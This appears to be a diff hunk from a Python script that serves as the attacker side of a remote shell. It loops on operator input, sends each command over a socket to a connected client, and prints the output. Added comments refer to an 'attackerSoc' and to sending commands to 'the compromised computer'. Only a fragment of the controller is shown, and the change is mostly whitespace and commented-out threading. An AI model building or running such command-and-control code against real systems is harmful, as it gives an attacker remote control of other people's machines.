@@ -14,8 +14,12 @@ with socket.socket() as soc:
     while command.lower() != "q":
         command = input("Enter Command>>> ")  
         if not command.strip():
-            continue 
+            continue
+
         client.send(command.encode())  
         
         output = client.recv(4096).decode() 
         print(output)
+            # threading.Thread(target=send_command, args=(attackerSoc, command)).start()#thread for sending the command to the compromised computer
+            # time.sleep(1)
+            # threading.Thread(target=print_res, args=(attackerSoc,)).start()#thread for printing the result of the command to the cmd of the attacker
